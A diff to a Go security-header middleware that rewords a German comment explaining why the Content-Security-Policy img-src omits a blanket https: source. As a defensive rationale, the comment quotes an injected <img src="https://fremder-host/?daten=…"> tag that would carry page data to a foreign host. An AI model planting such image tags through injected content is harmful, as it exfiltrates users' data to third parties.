@@ -32,10 +32,9 @@ func Sicherheitskopfzeilen(next http.Handler) http.Handler {
 		// ändert sich bei jedem Zeichnen. Entfallen kann die Angabe erst, wenn diese Stellen
 		// CSS-Variablen nehmen.
 		//
-		// img-src ohne https: Mit einem pauschalen https: lüde ein aus Stammdaten
-		// eingeschleustes <img src="https://fremder-host/?daten=…"> im Druckfenster und trüge den
-		// Inhalt der gedruckten Liste nach außen; Skripte hält die Richtlinie auf, Bilder wären
-		// der offene Weg. Cover kommen deshalb über den eigenen Proxy
+		// img-src ohne https: Mit einem pauschalen https: lüde ein eingeschleustes
+		// <img src="https://fremder-host/?daten=…"> und trüge Inhalte der Seite nach außen;
+		// Skripte hält die Richtlinie auf, Bilder wären der offene Weg. Cover kommen deshalb über den eigenen Proxy
 		// (frontend/src/lib/utils/coverSrc.js), und kein Dritter erfährt, welche ISBN die Schule
 		// ansieht. data: und blob: bleiben für erzeugte Barcodes und QR-Codes und für die
 		// Vorschau einer Datei vor dem Hochladen.
